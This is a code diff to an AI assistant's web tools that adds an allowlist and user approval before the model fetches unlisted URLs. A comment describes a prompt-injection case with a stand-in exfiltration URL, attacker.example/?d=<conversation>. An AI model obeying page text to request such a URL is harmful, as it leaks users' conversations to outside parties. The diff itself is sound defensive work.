@@ -23,10 +23,47 @@ class SourceRef {
   };
 }
 
+/// Asks the user whether the model may open [url]. True allows this one
+/// request; the next request for a URL that was not allowed asks again.
+typedef FetchApprover = Future<bool> Function(Uri url);
+
 /// Shared by the tools of one assistant turn so citation numbers stay
 /// stable across several searches and page reads.
+///
+/// It also records the URLs this turn may open without asking: those in the
+/// user's message and in this turn's search results. Any other URL the model
+/// asks for goes to [confirmFetch] first, because a page can instruct the
+/// model to request `https://attacker.example/?d=<conversation>`.
 class AgentRunContext {
+  AgentRunContext({String userMessage = '', this.confirmFetch}) {
+    for (final match in _urlPattern.allMatches(userMessage)) {
+      allowUrl(match.group(0)!.replaceFirst(RegExp(r'[.,;:!?]+$'), ''));
+    }
+  }
+
+  static final _urlPattern = RegExp(
+    r'''https?://[^\s<>"'`()\[\]{}]+''',
+    caseSensitive: false,
+  );
+
+  /// Null refuses every URL that was not allowed.
+  final FetchApprover? confirmFetch;
+
+  final Set<String> _allowedUrls = {};
+
   final List<SourceRef> sources = [];
+
+  /// Lets the model open [url] this turn without asking.
+  void allowUrl(String url) {
+    final key = fetchUrlKey(url);
+    if (key != null) _allowedUrls.add(key);
+  }
+
+  /// Whether [url] came from the user's message or this turn's results.
+  bool isAllowedUrl(String url) {
+    final key = fetchUrlKey(url);
+    return key != null && _allowedUrls.contains(key);
+  }
 
   SourceRef addSource(String url, String title) {
     final existing = sources.where((source) => source.url == url).firstOrNull;
@@ -128,6 +165,7 @@ class WebSearchTool extends AgentTool {
     }
     final lines = <String>[_untrustedNote, ''];
     for (final result in results) {
+      context.allowUrl(result.url);
       final source = context.addSource(result.url, result.title);
       lines
         ..add('[${source.index}] ${result.title}')
@@ -175,7 +213,30 @@ class FetchUrlTool extends AgentTool {
     Map<String, Object?> arguments,
     AgentRunContext context,
   ) async {
-    final page = await tools.fetchPage((arguments['url'] ?? '').toString());
+    final url = (arguments['url'] ?? '').toString().trim();
+    if (!context.isAllowedUrl(url)) {
+      final uri = Uri.tryParse(url);
+      final web =
+          uri != null &&
+          (uri.scheme == 'https' || uri.scheme == 'http') &&
+          uri.host.isNotEmpty;
+      // Not a web address: fetchPage below refuses it without asking.
+      if (web) {
+        final approve = context.confirmFetch;
+        final allowed = approve != null && await approve(uri);
+        if (!allowed) {
+          return ToolOutcome(
+            content:
+                'Error: the user did not allow opening $url. Only pages '
+                'from the user\'s message or this turn\'s search results open '
+                'without asking. Answer with what you have.',
+            summary: 'Not allowed by you',
+            isError: true,
+          );
+        }
+      }
+    }
+    final page = await tools.fetchPage(url);
     final source = context.addSource(page.url, page.title);
     return ToolOutcome(
       content: [
@@ -190,6 +251,21 @@ class FetchUrlTool extends AgentTool {
       summary: page.title.isEmpty ? page.url : page.title,
     );
   }
+}
+
+/// [url] reduced to what decides which page opens: scheme and host in lower
+/// case, no default port, no fragment, no trailing slash on the path. Null
+/// when it is not an http(s) URL.
+String? fetchUrlKey(String url) {
+  final uri = Uri.tryParse(url.trim());
+  if (uri == null || uri.host.isEmpty) return null;
+  final scheme = uri.scheme.toLowerCase();
+  if (scheme != 'https' && scheme != 'http') return null;
+  final path = uri.path.replaceFirst(RegExp(r'/+$'), '');
+  final defaultPort = scheme == 'https' ? 443 : 80;
+  final port = uri.hasPort && uri.port != defaultPort ? ':${uri.port}' : '';
+  final query = uri.hasQuery ? '?${uri.query}' : '';
+  return '$scheme://${uri.host.toLowerCase()}$port$path$query';
 }
 
 /// The tools currently offered to models, based on Settings → Tools.
